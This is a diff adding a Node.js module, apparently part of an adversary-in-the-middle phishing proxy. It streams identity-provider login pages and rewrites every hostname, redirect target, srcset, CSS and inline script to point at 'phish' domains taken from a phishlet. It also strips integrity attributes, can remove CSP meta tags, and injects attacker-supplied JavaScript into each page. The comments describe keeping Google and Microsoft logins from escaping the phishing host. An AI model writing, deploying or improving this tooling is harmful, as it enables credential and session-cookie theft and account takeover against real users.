@@ -1,0 +1,622 @@
+'use strict';
+
+// Streaming HTML rewriter.
+//
+// Design notes
+// ------------
+// * Tokens come from parse5's SAX tokenizer (`parse5-sax-parser`, which is a
+//   thin Transform around `parse5/lib/tokenizer`). We never regex a whole
+//   document.
+// * Tags are re-serialised from their token attributes, because a streaming
+//   proxy cannot rely on byte offsets once chunks have been decoded. Attribute
+//   order is preserved; quoting is normalised to double quotes.
+// * Text tokens arrive entity-decoded, so text is re-escaped on output except
+//   inside rawtext (`script`, `style`) where it is passed through verbatim.
+// * Backpressure: `push()` returning false parks the `_transform` callback
+//   until `_read()` fires. The body is never accumulated except for
+//   `noscript` inner HTML (which must be parsed as HTML again).
+
+const { Transform } = require('stream');
+const { StringDecoder } = require('string_decoder');
+const SAX = require('parse5-sax-parser');
+
+const VOID = new Set([
+  'area', 'base', 'basefont', 'bgsound', 'br', 'col', 'embed', 'frame', 'hr',
+  'img', 'input', 'keygen', 'link', 'meta', 'param', 'source', 'track', 'wbr'
+]);
+
+const RAWTEXT_ESCAPE_FREE = new Set(['script', 'style', 'xmp', 'iframe', 'noembed', 'noframes', 'plaintext']);
+
+const URL_ATTRS = new Set([
+  'href', 'src', 'action', 'formaction', 'poster', 'data', 'cite', 'background',
+  'longdesc', 'usemap', 'manifest', 'codebase', 'archive', 'xlink:href', 'ping',
+  'profile', 'classid', 'icon'
+]);
+
+const SKIP_SCHEMES = /^(?:#|mailto:|tel:|javascript:|data:|blob:|about:|chrome:|file:|ftp:|ws:|wss:|sms:|magnet:|callto:|skype:)/i;
+
+const NAMED_ENTITIES = { '&': '&amp;', '<': '&lt;', '>': '&gt;' };
+
+function escapeText(s) {
+  return String(s).replace(/[&<>]/g, (c) => NAMED_ENTITIES[c]);
+}
+
+function escapeAttr(s) {
+  return String(s)
+    .replace(/&/g, '&amp;')
+    .replace(/"/g, '&quot;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/\u00a0/g, '&nbsp;');
+}
+
+function escapeRegExp(s) {
+  return s.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+}
+
+function normaliseHost(h) {
+  return String(h || '').trim().toLowerCase().replace(/\.$/, '');
+}
+
+// ---------------------------------------------------------------------------
+// Host map
+// ---------------------------------------------------------------------------
+
+// Accepts [{orig, phish}] or {orig: phish}. Also accepts entries with
+// `orig_sub`/`domain` shape coming straight from a phishlet.
+function buildHostMap(hosts, baseDomain) {
+  const entries = [];
+  const push = (orig, phish) => {
+    const o = normaliseHost(orig);
+    const p = normaliseHost(phish);
+    if (!o || !p || o === p) return;
+    entries.push({ orig: o, phish: p });
+  };
+
+  if (Array.isArray(hosts)) {
+    for (const h of hosts) {
+      if (!h) continue;
+      if (typeof h === 'string') {
+        const [o, p] = h.split('=');
+        push(o, p);
+      } else if (h.orig) {
+        push(h.orig, h.phish);
+      } else if (h.domain) {
+        const origHost = h.orig_sub ? `${h.orig_sub}.${h.domain}` : h.domain;
+        const phishHost = h.phish_sub ? `${h.phish_sub}.${baseDomain}` : baseDomain;
+        push(origHost, phishHost);
+      }
+    }
+  } else if (hosts && typeof hosts === 'object') {
+    for (const [o, p] of Object.entries(hosts)) push(o, p);
+  }
+
+  // Longest origin first so `a.b.c` wins over `b.c`.
+  entries.sort((a, b) => b.orig.length - a.orig.length);
+
+  const exact = new Map(entries.map((e) => [e.orig, e.phish]));
+  const byDomain = new Map();
+  for (const e of entries) {
+    const parts = e.orig.split('.');
+    if (parts.length >= 2) {
+      const parent = parts.slice(-2).join('.');
+      if (!byDomain.has(parent)) byDomain.set(parent, e.phish);
+    }
+  }
+
+  return { entries, exact, byDomain };
+}
+
+function mapHost(host, map) {
+  const h = normaliseHost(host);
+  if (!h) return null;
+  if (map.exact.has(h)) return map.exact.get(h);
+  for (const e of map.entries) {
+    if (h.endsWith(`.${e.orig}`)) return `${h.slice(0, h.length - e.orig.length - 1)}.${e.phish}`;
+  }
+  // Parent-domain fallback absorbs IdP drift (a new `foo.gstatic.com` still
+  // routes to the phish base instead of leaking straight to Google).
+  const parts = h.split('.');
+  if (parts.length >= 2) {
+    const parent = parts.slice(-2).join('.');
+    if (map.byDomain.has(parent)) {
+      const sub = parts.slice(0, -2).join('.');
+      const target = map.byDomain.get(parent);
+      return sub ? `${sub}.${target}` : target;
+    }
+  }
+  return null;
+}
+
+// Textual host replacement used for inline <script>/<style> text, meta content,
+// query strings and any string attribute that may embed a URL.
+//
+// We match *whole hostnames* rather than mapped hosts as substrings. That is
+// what makes percent-encoded redirect targets (`continue=https%3A%2F%2F...`),
+// subdomain drift and lookalike strings (`xlogin.microsoftonline.com`) all
+// behave: every hostname token is resolved through the same `mapHost` used for
+// real URLs, so there is exactly one mapping rule in the codebase.
+const HOSTNAME_TOKEN = /[A-Za-z0-9](?:[A-Za-z0-9-]*[A-Za-z0-9])?(?:\.[A-Za-z0-9](?:[A-Za-z0-9-]*[A-Za-z0-9])?)+/g;
+
+// Map every hostname token in a free-form string. Handles the case where a
+// token is glued to a preceding percent-escape: in
+// `continue=https%3A%2F%2Fmyaccount.google.com` the tokenizer sees
+// `2Fmyaccount.google.com`, because `%` is not a token character. Two hex
+// digits directly after a `%` are part of the escape, not the hostname, so
+// peel them off and put them back untouched.
+function mapHostTokens(str, map) {
+  if (typeof str !== 'string' || !str || !map.entries.length) return str;
+  return str.replace(HOSTNAME_TOKEN, (token, offset, whole) => {
+    let prefix = '';
+    let host = token;
+    if (/^[0-9A-Fa-f]{2}/.test(token) && whole[offset - 1] === '%') {
+      prefix = token.slice(0, 2);
+      host = token.slice(2);
+    }
+    if (!host || !host.includes('.')) return token;
+    if (/^\d+(?:\.\d+)+$/.test(host)) return token; // version strings / IPs
+    const mapped = mapHost(host, map);
+    return mapped ? prefix + mapped : token;
+  });
+}
+
+function buildTextReplacer(map) {
+  if (!map.entries.length) return (s) => s;
+  return (text) => mapHostTokens(text, map);
+}
+
+// ---------------------------------------------------------------------------
+// URL rewriting
+// ---------------------------------------------------------------------------
+
+// Replace mapped hostnames inside a free-form string (query values,
+// percent-encoded redirect targets). Hostnames are ASCII, so they survive
+// percent-encoding untouched and can be swapped in place without a
+// decode/re-encode round trip.
+function replaceEmbeddedHosts(str, map) {
+  if (typeof str !== 'string' || !str || !map.entries.length) return str;
+  return mapHostTokens(str, map);
+}
+
+function splitUrl(value) {
+  const m = /^([a-zA-Z][a-zA-Z0-9+.-]*:)?(\/\/[^/?#]*)?([/?][^#]*)?(#.*)?$/.exec(value);
+  if (!m) return { scheme: '', authority: null, rest: value, hash: '' };
+  return { scheme: m[1] || '', authority: m[2] || null, rest: m[3] || '', hash: m[4] || '' };
+}
+
+function rewriteUrl(value, map, baseHref) {
+  if (typeof value !== 'string') return value;
+  const raw = value;
+  const trimmed = raw.trim();
+  if (!trimmed) return raw;
+
+  if (baseHref !== undefined && baseHref !== null && trimmed.startsWith('/') && !trimmed.startsWith('//')) {
+    // Relative to root: leave alone; the document origin is already the
+    // phish host. Kept explicit so callers can reason about it.
+    return raw;
+  }
+  if (trimmed === '#' || SKIP_SCHEMES.test(trimmed)) return raw;
+
+  const { scheme, authority, rest, hash } = splitUrl(trimmed);
+
+  if (authority) {
+    const hostPort = authority.slice(2);
+    const portAt = hostPort.lastIndexOf(':');
+    const hasPort = portAt > -1 && /^\d+$/.test(hostPort.slice(portAt + 1));
+    const host = hasPort ? hostPort.slice(0, portAt) : hostPort;
+    const port = hasPort ? hostPort.slice(portAt) : '';
+    const mapped = mapHost(host, map);
+    const newPort = port === ':443' || port === ':80' ? '' : port;
+    // Query/fragment may carry a percent-encoded redirect target
+    // (`continue=https%3A%2F%2Fmyaccount.google.com`), which also needs the
+    // phish host or Google bounces off-site mid-login.
+    const tail = replaceEmbeddedHosts(rest, map) + replaceEmbeddedHosts(hash, map);
+    if (mapped) return `${scheme}//${mapped}${newPort}${tail}`;
+    return `${scheme}//${host}${port}${tail}`;
+  }
+
+  // No authority: an embedded host such as "login.microsoftonline.com/path".
+  if (/^[a-z0-9-]+(\.[a-z0-9-]+)+([/:?#]|$)/i.test(trimmed)) {
+    const mapped = mapHost(trimmed.split(/[/?#]/)[0], map);
+    if (mapped) return trimmed.replace(trimmed.split(/[/?#]/)[0], mapped);
+  }
+  return replaceEmbeddedHosts(raw, map);
+}
+
+// srcset grammar is "url [descriptor], url [descriptor]". A `data:` URL may
+// itself contain commas, so a plain split(',') corrupts it. Parse properly.
+function rewriteSrcset(value, map, baseHref) {
+  if (typeof value !== 'string') return value;
+  const src = value;
+  const out = [];
+  let i = 0;
+  const n = src.length;
+  const isSpace = (c) => c === ' ' || c === '\t' || c === '\n' || c === '\r' || c === '\f';
+
+  while (i < n) {
+    while (i < n && (isSpace(src[i]) || src[i] === ',')) i++;
+    if (i >= n) break;
+
+    const urlStart = i;
+    let inUrl = true;
+    while (i < n && inUrl) {
+      const c = src[i];
+      if (isSpace(c)) inUrl = false;
+      else if (c === ',' && !/^data:/i.test(src.slice(urlStart, i))) inUrl = false;
+      else i++;
+    }
+    const url = src.slice(urlStart, i);
+
+    let descEnd = i;
+    while (descEnd < n && src[descEnd] !== ',') descEnd++;
+    const desc = src.slice(i, descEnd);
+
+    out.push(rewriteUrl(url, map, baseHref) + desc.replace(/\s+$/, ''));
+    i = descEnd + 1;
+  }
+
+  if (out.length === 0) return value;
+  return out.join(', ');
+}
+
+const CSP_REWRITE = /(https?:\/\/[^\s'";,]+)/g;
+
+function rewriteCspContent(value, replaceHosts) {
+  if (typeof value !== 'string') return value;
+  return value.replace(CSP_REWRITE, (m) => replaceHosts(m));
+}
+
+function rewriteMetaRefresh(content, map) {
+  if (typeof content !== 'string') return content;
+  return content.replace(/(url\s*=\s*)(['"]?)([^'";]+)\2/i, (m, p, q, url) => p + q + rewriteUrl(url, map) + q);
+}
+
+// ---------------------------------------------------------------------------
+// Token -> HTML core
+// ---------------------------------------------------------------------------
+
+class HtmlRewriter {
+  constructor(options = {}) {
+    this.map = options.hostMap || buildHostMap(options.hosts || [], options.baseDomain);
+    this.replaceHosts = buildTextReplacer(this.map);
+    this.policy = Object.assign({
+      strip_integrity: true,
+      rewrite_js: true,
+      rewrite_css: true,
+      strip_csp_meta: false,
+      inject_base: false
+    }, options.policy || {});
+    this.baseHref = options.baseHref || null;
+    this.injectJs = options.injectJs || '';
+    this.injectCss = options.injectCss || '';
+    this.sink = options.sink || (() => {});
+    this.stack = [];
+    this.rawtext = null;
+    this.noscriptDepth = 0;
+    this.noscriptBuf = '';
+    this.injectedJs = false;
+    this.injectedCss = false;
+    this.injectedBase = false;
+    this.sawHtml = false;
+    this.sawBody = false;
+    this.doctypeEmitted = false;
+    this.foreignDepth = 0;
+    this.stats = { tags: 0, urls: 0, integrity: 0, jsRewrites: 0 };
+  }
+
+  write(s) {
+    if (s) this.sink(s);
+  }
+
+  // Called when the SAX parser reports a doctype token.
+  doctype(tok) {
+    if (this.doctypeEmitted) return;
+    this.doctypeEmitted = true;
+    const pub = tok.publicId ? ` PUBLIC "${tok.publicId}"` : '';
+    const sys = tok.systemId ? ` "${tok.systemId}"` : '';
+    this.write(`<!DOCTYPE ${tok.name || 'html'}${pub}${sys}>`);
+  }
+
+  startTag(tok) {
+    const tag = tok.tagName.toLowerCase();
+    const attrs = [];
+    let typeAttr = null;
+
+    for (const a of tok.attrs || []) {
+      const name = (a.name || '').toLowerCase();
+      if (!name) continue;
+      let value = a.value;
+
+      if (name === 'integrity' && this.policy.strip_integrity) {
+        this.stats.integrity++;
+        continue;
+      }
+
+      if (name === 'srcset' || name === 'imagesrcset') {
+        value = rewriteSrcset(value, this.map, this.baseHref);
+        this.stats.urls++;
+      } else if (URL_ATTRS.has(name) && !(name === 'data' && tag !== 'object')) {
+        if (name === 'ping') {
+          value = String(value || '').split(/\s+/).filter(Boolean)
+            .map((u) => rewriteUrl(u, this.map, this.baseHref)).join(' ');
+        } else {
+          value = rewriteUrl(value, this.map, this.baseHref);
+        }
+        this.stats.urls++;
+      } else if (name === 'style') {
+        value = this.rewriteCssText(value);
+      } else if (name === 'content' && tag === 'meta') {
+        value = rewriteMetaRefresh(value, this.map);
+        value = rewriteCspContent(value, this.replaceHosts);
+      } else if (this.policy.rewrite_js && /^on[a-z]+$/.test(name) && this.injectJsEligible(value)) {
+        value = this.rewriteJsText(value);
+      }
+
+      if (name === 'type') typeAttr = String(value || '').toLowerCase();
+
+      // parse5 exposes namespaced attributes (xlink:href, xml:lang) as
+      // { prefix, name }; re-serialise them with the prefix or SVG icon
+      // sprites break.
+      const qualified = a.prefix ? `${a.prefix}:${name}` : name;
+      attrs.push([qualified, value === undefined || value === null ? '' : String(value)]);
+    }
+
+    if (this.policy.strip_csp_meta && tag === 'meta') {
+      const httpEquiv = attrs.find((a) => a[0] === 'http-equiv');
+      if (httpEquiv && /content-security-policy/i.test(httpEquiv[1])) return;
+    }
+
+    this.stats.tags++;
+    const attrStr = attrs.map(([n, v]) => ` ${n}="${escapeAttr(v)}"`).join('');
+    const selfClose = tok.selfClosing && (this.foreignDepth > 0 || !VOID.has(tag));
+    this.write(`<${tag}${attrStr}${selfClose ? ' /' : ''}>`);
+
+    if (tag === 'html') this.sawHtml = true;
+    if (tag === 'body') this.sawBody = true;
+
+    if (this.policy.inject_base && !this.injectedBase && this.baseHref) {
+      if (tag === 'head' || (!this.sawHtml && tag === 'meta')) {
+        if (tag === 'head') this.write(`<base href="${escapeAttr(this.baseHref)}">`);
+        this.injectedBase = true;
+      }
+    }
+
+    if (this.injectCss && !this.injectedCss && tag === 'head') {
+      this.write(`<style data-aitm="1">${this.injectCss}</style>`);
+      this.injectedCss = true;
+    }
+
+    if (tag === 'svg' || tag === 'math') this.foreignDepth++;
+    this.stack.push(tag);
+
+    if (tag === 'script' || tag === 'style') this.rawtext = { tag, type: typeAttr };
+    if (tag === 'noscript') {
+      this.noscriptDepth++;
+      this.noscriptBuf = '';
+    }
+  }
+
+  endTag(tok) {
+    const tag = tok.tagName.toLowerCase();
+
+    if (tag === 'noscript' && this.noscriptDepth > 0) {
+      this.noscriptDepth--;
+      const inner = this.rewriteFragment(this.noscriptBuf);
+      this.noscriptBuf = '';
+      this.write(inner);
+    }
+
+    if (this.rawtext && this.rawtext.tag === tag) this.rawtext = null;
+
+    // Inject before the closing body tag so the script sits inside <body> and
+    // runs after the page's own inline scripts.
+    if (tag === 'body') this.maybeInjectJs();
+
+    if (!VOID.has(tag)) this.write(`</${tag}>`);
+
+    if (tag === 'svg' || tag === 'math') this.foreignDepth = Math.max(0, this.foreignDepth - 1);
+
+    const idx = this.stack.lastIndexOf(tag);
+    if (idx > -1) this.stack.length = idx;
+
+    if (!this.sawBody && tag === 'html') this.maybeInjectJs();
+    if (tag === 'head' && this.injectCss && !this.injectedCss) {
+      this.write(`<style data-aitm="1">${this.injectCss}</style>`);
+      this.injectedCss = true;
+    }
+  }
+
+  text(tok) {
+    if (this.noscriptDepth > 0) {
+      this.noscriptBuf += tok.text;
+      return;
+    }
+
+    if (this.rawtext) {
+      if (this.rawtext.tag === 'style') {
+        this.write(this.policy.rewrite_css ? this.rewriteCssText(tok.text) : tok.text);
+        this.stats.jsRewrites++;
+        return;
+      }
+      const jsLike = !this.rawtext.type ||
+        /javascript|ecmascript|module|json|ld\+json/.test(this.rawtext.type);
+      if (jsLike && this.policy.rewrite_js) {
+        this.write(this.rewriteJsText(tok.text));
+        this.stats.jsRewrites++;
+      } else {
+        this.write(tok.text);
+      }
+      return;
+    }
+
+    this.write(escapeText(tok.text));
+  }
+
+  comment(tok) {
+    if (this.noscriptDepth > 0) {
+      this.noscriptBuf += `<!--${tok.text}-->`;
+      return;
+    }
+    this.write(`<!--${tok.text}-->`);
+  }
+
+  finish() {
+    if (!this.doctypeEmitted && this.sawHtml) this.write('<!DOCTYPE html>');
+    this.maybeInjectJs();
+    if (!this.injectedCss && this.injectCss) {
+      this.write(`<style data-aitm="1">${this.injectCss}</style>`);
+      this.injectedCss = true;
+    }
+  }
+
+  maybeInjectJs() {
+    if (this.injectedJs || !this.injectJs) return;
+    this.injectedJs = true;
+    this.write(`<script data-aitm="1">${this.injectJs}</script>`);
+  }
+
+  injectJsEligible(value) {
+    return typeof value === 'string' && value.length > 0;
+  }
+
+  rewriteJsText(text) {
+    if (typeof text !== 'string' || !text) return text;
+    return this.replaceHosts(text);
+  }
+
+  rewriteCssText(text) {
+    if (typeof text !== 'string' || !text) return text;
+    let out = this.replaceHosts(text);
+    out = out.replace(/url\(\s*(['"]?)([^'")]+)\1\s*\)/gi, (m, q, url) => {
+      const rewritten = rewriteUrl(url, this.map, this.baseHref);
+      return `url(${q}${rewritten}${q})`;
+    });
+    return out;
+  }
+
+  // noscript content is raw text to the tokenizer but HTML to the browser, so
+  // it gets a second pass. Bounded by the size of the noscript block.
+  rewriteFragment(html) {
+    if (!html) return html;
+    const sub = new HtmlRewriter({
+      hostMap: this.map,
+      policy: this.policy,
+      baseHref: this.baseHref,
+      injectJs: '',
+      injectCss: ''
+    });
+    const chunks = [];
+    sub.sink = (s) => chunks.push(s);
+    const parser = new SAX({ sourceCodeLocationInfo: false });
+    parser.on('doctype', (t) => sub.doctype(t));
+    parser.on('startTag', (t) => sub.startTag(t));
+    parser.on('endTag', (t) => sub.endTag(t));
+    parser.on('text', (t) => sub.text(t));
+    parser.on('comment', (t) => sub.comment(t));
+    parser.end(html);
+    sub.finish();
+    return chunks.join('');
+  }
+}
+
+// ---------------------------------------------------------------------------
+// Stream wrapper
+// ---------------------------------------------------------------------------
+
+class RewriterStream extends Transform {
+  constructor(options = {}) {
+    super({ encoding: null });
+    this.core = new HtmlRewriter(Object.assign({}, options, {
+      sink: (s) => {
+        if (!this.push(Buffer.from(s, 'utf8'))) this.blocked = true;
+      }
+    }));
+    this.decoder = new StringDecoder('utf8');
+    this.parser = new SAX({ sourceCodeLocationInfo: false });
+    this.parser.on('doctype', (t) => this.core.doctype(t));
+    this.parser.on('startTag', (t) => this.core.startTag(t));
+    this.parser.on('endTag', (t) => this.core.endTag(t));
+    this.parser.on('text', (t) => this.core.text(t));
+    this.parser.on('comment', (t) => this.core.comment(t));
+    this.blocked = false;
+    this.pendingCb = null;
+  }
+
+  _transform(chunk, enc, cb) {
+    this.blocked = false;
+    this.pendingCb = cb;
+    const str = Buffer.isBuffer(chunk) ? this.decoder.write(chunk) : String(chunk);
+    try {
+      this.parser.write(str);
+    } catch (err) {
+      this.pendingCb = null;
+      return cb(err);
+    }
+    if (!this.blocked && this.pendingCb) {
+      const done = this.pendingCb;
+      this.pendingCb = null;
+      done();
+    }
+  }
+
+  _flush(cb) {
+    try {
+      const tail = this.decoder.end();
+      if (tail) this.parser.write(tail);
+      this.parser.end('');
+      this.core.finish();
+    } catch (err) {
+      return cb(err);
+    }
+    cb();
+  }
+
+  _read(size) {
+    const cb = this.pendingCb;
+    if (cb) {
+      this.pendingCb = null;
+      this.blocked = false;
+      cb();
+    }
+    super._read(size);
+  }
+}
+
+// ---------------------------------------------------------------------------
+// Synchronous helpers
+// ---------------------------------------------------------------------------
+
+function rewriteHtml(html, options = {}) {
+  const chunks = [];
+  const core = new HtmlRewriter(Object.assign({}, options, { sink: (s) => chunks.push(s) }));
+  const parser = new SAX({ sourceCodeLocationInfo: false });
+  parser.on('doctype', (t) => core.doctype(t));
+  parser.on('startTag', (t) => core.startTag(t));
+  parser.on('endTag', (t) => core.endTag(t));
+  parser.on('text', (t) => core.text(t));
+  parser.on('comment', (t) => core.comment(t));
+  parser.end(html);
+  core.finish();
+  return chunks.join('');
+}
+
+function streamHtml(options = {}) {
+  return new RewriterStream(options);
+}
+
+module.exports = {
+  HtmlRewriter,
+  RewriterStream,
+  rewriteHtml,
+  streamHtml,
+  rewriteUrl,
+  rewriteSrcset,
+  rewriteMetaRefresh,
+  buildHostMap,
+  buildTextReplacer,
+  mapHost,
+  escapeText,
+  escapeAttr,
+  VOID,
+  URL_ATTRS
+};
